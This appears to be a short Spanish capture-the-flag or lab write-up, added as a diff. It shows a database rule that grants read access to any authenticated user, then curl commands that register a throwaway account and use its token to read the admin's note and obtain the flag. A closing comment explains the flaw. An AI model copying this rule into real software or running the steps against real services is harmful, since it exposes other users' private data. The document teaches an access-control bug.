@@ -1,0 +1,8 @@
+# titulo: El bug: cualquier usuario autenticado lee la nota del admin
+# Regla vulnerable:  match /notas/{uid} { allow read: if request.auth != null; }
+$ curl -X POST ".../accounts:signUp?key=lab" \
+    -d '{"email":"random@example.test","password":"lab12345","returnSecureToken":true}'
+usuario random@example.test creado (idToken obtenido)
+$ curl -H "Authorization: Bearer <idToken>" .../notas/admin
+LEIDO -> FLAG{reglas_que_no_miran_el_uid}
+# "auth != null" solo pide estar logueado. No comprueba que la nota sea TUYA.
